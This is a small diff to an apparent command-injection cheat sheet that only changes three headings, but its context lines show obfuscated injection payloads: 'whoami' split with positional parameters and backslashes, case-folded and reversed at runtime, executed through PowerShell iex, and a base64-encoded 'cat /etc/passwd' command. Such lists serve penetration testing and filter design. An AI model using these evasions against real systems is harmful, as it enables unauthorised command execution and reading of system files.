@@ -97,7 +97,7 @@ who$@ami                                    # Linux only -- positional parameter
 w\ho\am\i                                   # Linux only -- backslash insertion
 ```
 
-### Advanced Obfuscation -- Case Manipulation
+### Advanced Obfuscation - Case Manipulation
 
 ```
 $(tr "[A-Z]" "[a-z]"<<<"WhOaMi")            # case-fold at runtime (avoid using filtered chars like space -- swap for %09)
@@ -105,7 +105,7 @@ $(a="WhOaMi";printf %s "${a,,}")            # alternate case-folding technique
 WhOaMi                                      # Windows CMD/PowerShell -- natively case-insensitive, no trick needed
 ```
 
-### Advanced Obfuscation -- Reversed Commands
+### Advanced Obfuscation - Reversed Commands
 
 ```
 echo 'whoami' | rev                         # -> imaohw
@@ -114,7 +114,7 @@ $(rev<<<'imaohw')                           # Linux -- reverse back and execute 
 iex "$('imaohw'[-1..-20] -join '')"         # PowerShell -- reverse back and execute
 ```
 
-### Advanced Obfuscation -- Encoded Commands
+### Advanced Obfuscation - Encoded Commands
 
 ```
 echo -n 'cat /etc/passwd | grep 33' | base64              # encode the full payload (avoids filtered chars entirely)
